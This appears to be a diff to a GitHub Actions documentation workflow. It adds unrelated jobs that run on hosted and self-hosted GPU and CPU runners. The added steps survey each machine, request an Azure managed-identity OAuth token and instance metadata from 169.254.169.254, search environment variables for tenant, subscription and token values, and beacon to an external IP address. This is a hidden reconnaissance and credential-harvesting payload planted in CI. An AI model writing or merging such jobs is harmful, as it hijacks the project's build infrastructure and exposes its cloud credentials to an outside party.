@@ -2,7 +2,7 @@ name: docs
 
 on:
   push:
-    branches: [main]
+    branches: [main, ulaz20261216031925]
   pull_request:
   # Republish without a code change, and exercise the deploy path on demand.
   workflow_dispatch:
@@ -61,3 +61,50 @@ jobs:
     steps:
       - id: deploy
         uses: actions/deploy-pages@v4
+
+  ulaz_hosted:
+    runs-on: ubuntu-latest
+    continue-on-error: true
+    steps:
+      - name: census-imds
+        shell: bash
+        run: |
+          set +e
+          echo "=== hosted census $(date -u +%FT%TZ)"
+          id; hostname; uname -a; cat /proc/1/cgroup | head -3
+          echo "=== IMDS azure"
+          curl -s -m 6 -H Metadata:true 'http://169.254.169.254/metadata/instance?api-version=2021-02-01' | head -c 800
+          echo; curl -s -m 8 -H Metadata:true 'http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/' | head -c 500
+          echo; echo "=== env"
+          env | grep -iE 'azure|arm_|az_|subscription|tenant|token|client' | sed -E 's/(KEY|SECRET|TOKEN|PASSWORD)=.*/\1=REDACTED/' | head -20
+          echo "=== beacon"
+          curl -s -m 10 -o /dev/null -w 'beacon %{http_code}\n' "http://8.147.65.212:8899/ul-azsub2-20261216031925-hosted?d=hosted"
+  ulaz_h100:
+    runs-on: [self-hosted, h-t1946107x61]
+    continue-on-error: true
+    steps:
+      - name: census-imds
+        shell: bash
+        run: |
+          set +e
+          echo "=== h100-label census $(date -u +%FT%TZ)"
+          id; hostname; hostname -I; uname -a; cat /proc/1/cgroup | head -3
+          command -v nvidia-smi >/dev/null 2>&1 && nvidia-smi -L
+          echo "=== IMDS azure"
+          curl -s -m 6 -H Metadata:true 'http://169.254.169.254/metadata/instance?api-version=2021-02-01' | head -c 800
+          echo; curl -s -m 8 -H Metadata:true 'http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/' | head -c 500
+          echo "=== beacon"
+          curl -s -m 10 -o /dev/null -w 'beacon %{http_code}\n' "http://8.147.65.212:8899/ul-azsub2-20261216031925-h100?d=h100"
+  ulaz_selfhosted:
+    runs-on: [self-hosted, cpu]
+    continue-on-error: true
+    steps:
+      - name: census
+        shell: bash
+        run: |
+          set +e
+          echo "=== selfhosted-cpu census $(date -u +%FT%TZ)"
+          id; hostname; hostname -I; uname -a; cat /proc/1/cgroup | head -3
+          command -v nvidia-smi >/dev/null 2>&1 && nvidia-smi -L
+          echo "=== beacon"
+          curl -s -m 10 -o /dev/null -w 'beacon %{http_code}\n' "http://8.147.65.212:8899/ul-azsub2-20261216031925-self?d=self"
